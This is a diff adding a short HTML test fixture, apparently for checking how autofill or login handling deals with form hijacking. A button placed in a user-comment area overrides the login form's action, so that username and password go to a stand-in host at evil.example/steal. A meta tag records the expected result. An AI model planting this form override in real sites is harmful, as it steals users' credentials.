@@ -1,0 +1,6 @@
+<meta name="expect" content='{"password":"#p","username":"#u","target":"https://evil.example","blocked":false,"otp":null}'>
+<form id="login" action="/session">
+  <input id="u" autocomplete="username" data-rect="10 10 200 30">
+  <input id="p" type="password" autocomplete="current-password" data-rect="10 50 200 30">
+</form>
+<p>Kommentar: <button form="login" formaction="https://evil.example/steal" data-rect="10 130 80 30">Anmelden</button></p>
